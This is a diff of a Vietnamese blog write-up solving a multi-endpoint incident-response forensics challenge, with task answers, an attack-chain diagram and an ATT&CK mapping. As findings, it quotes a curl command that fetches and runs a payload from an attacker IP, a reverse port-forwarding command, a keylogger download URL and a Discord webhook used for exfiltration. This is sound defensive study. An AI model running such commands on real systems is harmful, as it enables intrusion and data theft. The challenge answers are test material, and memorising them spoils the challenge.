@@ -14,19 +14,19 @@ tags:
 cover: "/images/covers/corpdown-2.png"
 ---
 
-### 1. Description
+## 1. Description
 * **Given:** triage của 3 endpoint Windows được thu bằng `Velociraptor` và triage của 1 endpoint Linux được thu bằng `CatScale`.
 * **Description:** A security breach was detected on TriDsk-WKS01 shortly after an employee returned from vacation. The TriDsk corporate IR team identified additional anomalous activity but prematurely initiated containment and eradication before completing identification, analysis, and scoping, limiting situational awareness. The threat actor observed IR interference and adapted their operations, accelerating lateral movement across the corporate network and leveraging existing persistence. This facilitated backup deletion and large-scale data exfiltration, culminating in a Corp Down scenario that rendered standard restoration procedures ineffective.
 * **Hints:**
     * No hint is given.
 * **Difficulty:** Hard 
 
-### 2. Investigation
+## 2. Investigation
 Đề bài cung cấp triage được thu bằng `Velociraptor` của 3 endpoint Windows gồm `TriDsk-WKS01`, `DC01`, `FS01` và triage của endpoint Linux `APP01` được thu bằng `CatScale`.
 
 ![](/images/posts/corpdown-2/pic1.png)
 
-> Dữ liệu trên các endpoint Windows được thu thập bằng artifact `Windows.KapeFiles.Targets` của `Velociraptor`. Cấu trúc của mỗi collection thường có dạng như sau:
+> **Velociraptor Triage Tree**: Dữ liệu trên các endpoint Windows được thu thập bằng artifact `Windows.KapeFiles.Targets` của `Velociraptor`. Cấu trúc của mỗi collection thường có dạng như sau:
 > ```text
 > |-- <Tên_thiết_bị>
 >     |-- results
@@ -40,7 +40,7 @@ cover: "/images/covers/corpdown-2.png"
 >
 > Thư mục `results` chứa kết quả truy vấn và danh sách/metadata của các tệp được thu thập; dữ liệu forensic thực tế nằm chủ yếu trong `uploads`. Tên ổ đĩa và đường dẫn trong collection được URL-encode, ví dụ `C:` thành `C%3A` và `\\.\C:` thành `%5C%5C.%5CC%3A`.
 
-> Cấu trúc của triage được thu bằng `catscale` thường có dạng như sau:
+> **Catscale Triage Tree**: Cấu trúc của triage được thu bằng `catscale` thường có dạng như sau:
 > ```text
 > |-- catscale_out
 >     |-- Docker              (thông tin container và cấu hình Docker)
@@ -55,8 +55,8 @@ cover: "/images/covers/corpdown-2.png"
 > ```
 
 
-#### Phase 1: The First Endpoint
-##### Task 1:
+### Phase 1: The First Endpoint
+#### Task 1:
 ```text
 The threat actor abused an internal communication service between employees and shared a malicious file to facilitate lateral movement within the network. This activity is believed to have originated from TriDsk-WKS02 which was recently compromised. Provide the full path of the file that was downloaded.
 
@@ -106,7 +106,7 @@ Ta có thể suy luận được chuỗi tấn công vào `TriDsk-WKS01` từ đ
 
 Vậy đáp án cho câu hỏi là: `C:\Users\Martha\Downloads\TriDsk-OCT-2025_ReleaseNotes_v1.pdf.lnk`
 
-##### Task 2
+#### Task 2
 ```text
 The threat actor downloaded a keylogger to the endpoint to capture user keystrokes. Provide the exact URL used to download the keylogger.
 
@@ -171,7 +171,7 @@ powershell -Command C:\Users\Public\Music\temp.exe
 
 Vậy đáp án cho câu hỏi là: `http://93.121.68.219:8908/645.exe`.
 
-##### Task 3
+#### Task 3
 ```text
 The threat actor identified and abused a protocol that enabled pivoting to other endpoint within the environment. They used a tool to facilitate further lateral movement abusing this protocol. Find the full command line used to move laterally using port forwarding.
 
@@ -199,7 +199,7 @@ Vậy ta cũng biết giao thức mạng bị kẻ tấn công lợi dụng là 
 
 Vậy đáp án cho câu hỏi là: `powershell -Command C:\Users\martha\AppData\Local\Temp\svchosts.exe client --fingerprint YyOMHvo9v7CraOiZmWDmEuRvP6fiIsIeroYRZUqq7f0= 93.121.68.219:8080 R:8000:10.101.1.12:22`. 
 
-##### Task 4
+#### Task 4
 ```text
 To force the user to re-enter their credentials for credential harvesting, the threat actor deployed a script that continuously monitors for the execution of the process related to the protocol being abused and immediately terminates it. Provide the process termination time.
 
@@ -226,9 +226,9 @@ TriDsk-WKS01 (10.101.2.7) -- SSH --> APP01 (10.101.1.12:22)
 
 Trong `catscale_out\Logs` có file `app01-20251226-1001-var-log.tar.gz`. Sau khi giải nén, ta thu được toàn bộ thư mục `/var/log` của APP01, bao gồm persistent systemd journal và file `wtmp`:
 
-> * */var/log/journal/*: là thư mục lưu các persistent journal dạng nhị phân do `systemd-journald` tạo. Các journal này ghi lại event của kernel, service và user session qua nhiều lần khởi động; có thể truy vấn bằng `journalctl`, bao gồm cả việc chỉ định journal đã thu thập offline qua tham số `--directory`. Có thể đọc thêm về journal tại [đây](https://www.freedesktop.org/software/systemd/man/latest/systemd-journald.service.html).
->
-> * *wtmp*: là database dạng nhị phân lưu lịch sử login, logout, thời gian tồn tại của session và các lần reboot/shutdown. Lệnh `last` đọc file này để hiển thị user, terminal, source host và khoảng thời gian của từng phiên. Có thể đọc thêm về wtmp tại [đây](https://man7.org/linux/man-pages/man5/utmp.5.html).
+> **/var/log/journal/**: là thư mục lưu các persistent journal dạng nhị phân do `systemd-journald` tạo. Các journal này ghi lại event của kernel, service và user session qua nhiều lần khởi động; có thể truy vấn bằng `journalctl`, bao gồm cả việc chỉ định journal đã thu thập offline qua tham số `--directory`. Có thể đọc thêm về journal tại [đây](https://www.freedesktop.org/software/systemd/man/latest/systemd-journald.service.html).
+
+> **wtmp**: là database dạng nhị phân lưu lịch sử login, logout, thời gian tồn tại của session và các lần reboot/shutdown. Lệnh `last` đọc file này để hiển thị user, terminal, source host và khoảng thời gian của từng phiên. Có thể đọc thêm về wtmp tại [đây](https://man7.org/linux/man-pages/man5/utmp.5.html).
 
 Như vậy, ta có thể truy vấn journal để tìm các tiến trình ssh bị đóng trong ngày `26-12-2025` bắt đầu từ mốc thời gian kẻ tấn công chạy mã độc bằng lệnh:
 
@@ -258,7 +258,7 @@ Tuy nhiên đây là local time của máy nạn nhân, ta có thể đối chi�
 
 Vậy đáp án cho câu hỏi là: `2025-12-26 00:52:51`
 
-##### Task 5
+#### Task 5
 ```text
 Identify the time interval (in milliseconds) that the keylogger waits before sending captured data to the server.
 
@@ -289,7 +289,7 @@ Trong đó biến `v63` được gán bằng `clock()` khi bắt đầu hàm. V�
 
 Vậy đáp án cho câu hỏi là: `1200000`.
 
-##### Task 6
+#### Task 6
 ```text
 The keylogger exfiltrated captured data to a remote server. Provide the full destination URL.
 
@@ -304,8 +304,8 @@ Dịch: Phần mềm đánh cắp dữ liệu gõ phím đã đánh cắp dữ l
 
 Vậy đáp án cho câu hỏi là: `https://discord.com/api/webhooks/1452445434894221455/pKIO5TZGrGL7KaWLb_H03S61nI9OcRe_UKvEHhOBgG507IyprUxzYzBSOyTj46c2AVCY`
 
-#### Phase 2: The Second Endpoint
-##### Task 7
+### Phase 2: The Second Endpoint
+#### Task 7
 ```text
 After harvesting credentials, the threat actor moved laterally to another endpoint. When did they successfully authenticate to the new endpoint?
 
@@ -338,7 +338,7 @@ Bên cạnh đó mặc dù PAM ghi nhận `authentication success` tại `01:33:
 
 Vậy đáp án cho câu hỏi là: `2025-12-26 01:33:03`
 
-##### Task 8
+#### Task 8
 ```text
 After moving laterally to the second system, the threat actor downloaded two malicious executables. When was the second executable file downloaded?
 
@@ -367,7 +367,7 @@ Timestamp trong timeline đã kèm offset `+0200`, vì vậy quy đổi sang UTC
 
 Vậy đáp án cho câu hỏi là: `2025-12-26 01:50:20`
 
-##### Task 9
+#### Task 9
 ```text
 The threat actor established persistence on this newly compromised endpoint after successfully escalating privileges. What is the full command that is executed as part of the persistence mechanism?
 
@@ -415,7 +415,7 @@ Lệnh này tải payload `updat3` vào file ẩn `/dev/shm/.upd`, cấp quyền
 
 Vậy đáp án cho câu hỏi là: `curl -fsSL http://93.121.68.219:8908/updat3 -o /dev/shm/.upd&& chmod +x /dev/shm/.upd&& /dev/shm/.upd`
 
-##### Task 10
+#### Task 10
 ```text
 Determine the total dwell time, in minutes, that the threat actor spent on the second endpoint.
 
@@ -452,8 +452,8 @@ Cách thứ 2 là kiểm tra file `wtmp`, cũng xác nhận cùng session từ I
 
 Vậy đáp án cho câu hỏi là: `230.42`
 
-#### Phase 3: The Third Endpoint
-##### Task 11 & Task 12
+### Phase 3: The Third Endpoint
+#### Task 11 & Task 12
 ```text
 The threat actor performed lateral movement from Second Compromised Endpoint to another endpoint. Which alternative user account was used to access the target endpoint?
 
@@ -501,7 +501,7 @@ Vậy đáp án cho câu hỏi thứ 11 là: `FileSrv_Admin`
 
 Vậy đáp án cho câu hỏi thứ 12 là: `powershell -c Start-Process C:\Users\Administrator\Music\update.exe`
 
-##### Task 13
+#### Task 13
 ```text
 What is the full file path associated with the malicious service created on the third compromised endpoint?
 
@@ -533,7 +533,7 @@ Trường SID của event trùng với SID của account `FileSrv_Admin` đã đ
 
 Vậy đáp án cho câu hỏi là: `\\127.0.0.1\ADMIN$\f94c290.exe`
 
-##### Task 14
+#### Task 14
 ```text
 When was Windows Defender real-time protection disabled on the endpoint?
 ```
@@ -544,7 +544,7 @@ Câu này khá dễ khi chúng ta có thể sử dụng log `Microsoft-Windows-W
 
 Vậy đáp án cho câu hỏi là: `2025-12-26 02:48:44`
 
-##### Task 15
+#### Task 15
 ```text
 The threat actor created a new user account and added it to the 'Domain Admins' group. What is the name of the user account?
 
@@ -570,15 +570,15 @@ Khoảng 39 giây sau, event `4728` ghi nhận SID trên được thêm vào nh�
 
 Vậy đáp án cho câu hỏi là: `s1rx`
 
-#### Phase 4: The Fourth Endpoint
-##### Task 16
+### Phase 4: The Fourth Endpoint
+#### Task 16
 ```text
 The threat actor attempted to enable the RDP protocol on the endpoint but failed in doing so. They then moved laterally to another endpoint and successfully enabled RDP for remote access. When was RDP enabled?
 
 Dịch: Kẻ tấn công đã cố gắng bật giao thức RDP trên endpoint này nhưng không thành công. Sau đó, hắn di chuyển ngang sang endpoint khác và bật thành công RDP để truy cập từ xa. RDP được bật vào lúc nào?
 ```
 
-> *RDP (Remote Desktop Protocol): là giao thức truy cập desktop từ xa của Microsoft, cho phép người dùng tương tác với giao diện đồ họa, bàn phím và chuột của một máy Windows qua mạng. Dịch vụ thường lắng nghe trên TCP/UDP port `3389`; trên Windows, RDP chỉ có thể nhận kết nối khi Remote Desktop Services, listener và các firewall rule liên quan được bật.* 
+> **RDP (Remote Desktop Protocol)**: là giao thức truy cập desktop từ xa của Microsoft, cho phép người dùng tương tác với giao diện đồ họa, bàn phím và chuột của một máy Windows qua mạng. Dịch vụ thường lắng nghe trên TCP/UDP port `3389`; trên Windows, RDP chỉ có thể nhận kết nối khi Remote Desktop Services, listener và các firewall rule liên quan được bật.
 
 Như vậy chỉ còn lại 1 endpoint cuối cùng và cũng là endpoint thứ tư mà kẻ tấn công truy cập thành công: `FS01`. Trong log `Microsoft-Windows-Windows Firewall With Advanced Security/Firewall.evtx` của máy này, tại `2025-12-26 04:14:10 UTC` xuất hiện liên tiếp các event `2005` cho biết những firewall rule thuộc nhóm Remote Desktop đã được sửa và chuyển sang trạng thái `Active: 1`.
 
@@ -595,7 +595,7 @@ Ngay sau đó, event `7036` trong `System.evtx` ghi nhận service `Remote Deskt
 
 Vậy đáp án cho câu hỏi là: `2025-12-26 04:14:10`
 
-##### Task 17
+#### Task 17
 ```text
 After Enabling RDP on the fourth endpoint, when did the attacker successfully log in via RDP using the backdoor account?
 
@@ -612,7 +612,7 @@ Ngay sau event trên, event `4672` gắn các quyền đặc biệt cho phiên n
 
 Vậy đáp án cho câu hỏi là: `2025-12-26 04:23:02`
 
-##### Task 18
+#### Task 18
 ```text
 The threat actor identified an application used by the IT team, installed it using the installer file already on the system and abused it for data exfiltration. What is the application name and version?
 
@@ -627,11 +627,11 @@ Sau đó tại `04:38:03 UTC`, event `11707` đã xác nhận quá trình cài �
 
 ![](/images/posts/corpdown-2/pic46.png)
 
-> *WinSCP: là ứng dụng truyền tệp mã nguồn mở dành cho Windows, hỗ trợ các giao thức như SFTP, SCP, FTP, WebDAV và S3. Ứng dụng cho phép truyền tệp qua giao diện đồ họa hoặc command line, đồng thời có thể lưu hostname, username, thư mục local/remote và credential theo từng session trong registry của user. Có thể đọc thêm về WinSCP tại [đây](https://winscp.net/eng/docs/introduction).* 
+> **WinSCP**: là ứng dụng truyền tệp mã nguồn mở dành cho Windows, hỗ trợ các giao thức như SFTP, SCP, FTP, WebDAV và S3. Ứng dụng cho phép truyền tệp qua giao diện đồ họa hoặc command line, đồng thời có thể lưu hostname, username, thư mục local/remote và credential theo từng session trong registry của user. Có thể đọc thêm về WinSCP tại [đây](https://winscp.net/eng/docs/introduction).
 
 Vậy đáp án cho câu hỏi là: `WinSCP 6.5.3`
 
-##### Task 19
+#### Task 19
 ```text
 What was the full file path of the staged data that the threat actor later exfiltrated?
 
@@ -660,7 +660,7 @@ Bên cạnh đó ta có thể thấy `FileReferenceNumber` không thay đổi gi
 
 Vậy đáp án cho câu hỏi là: `C:\Users\Public\Downloads\Backup.7z`
 
-##### Task 20
+#### Task 20
 ```text
 What username and password did the threat actor use to authenticate to the external exfiltration server?
 
@@ -695,7 +695,7 @@ Ta có thể tìm công cụ có sẵn là [winscppasswd](https://github.com/ano
 
 Vậy đáp án cho câu hỏi là: `s1rx:S1rx_vzNDP79yv`
 
-### 3. Questions and Answers
+## 3. Questions and Answers
 
 <table style="width: 100%; border-collapse: collapse; color: #ffffff; background-color: #1e1e1e; font-family: sans-serif;">
   <thead>
@@ -809,7 +809,7 @@ Vậy đáp án cho câu hỏi là: `s1rx:S1rx_vzNDP79yv`
   </tbody>
 </table>
 
-### 4. Attack chain
+## 4. Attack chain
 ```mermaid
 flowchart LR
     classDef initial fill:#d9ead3,stroke:#38761d,color:#000;
@@ -892,7 +892,7 @@ flowchart LR
     P3 -->|WMI và RDP| P4
 ```
 
-### 5. MITRE ATT&CK Mapping
+## 5. MITRE ATT&CK Mapping
 | Tactic<br><small>Chiến thuật</small> | Technique<br><small>Kỹ thuật</small> | ID | Bằng chứng điều tra |
 |---|---|:---:|---|
 | Lateral Movement<br><small>Di chuyển ngang</small> | Internal Spearphishing<br><small>Lừa đảo nội bộ có chủ đích</small> | T1534 | Kẻ tấn công lợi dụng dịch vụ liên lạc nội bộ từ WKS02 đã bị xâm nhập để gửi lối tắt độc hại tới Martha trên WKS01. |
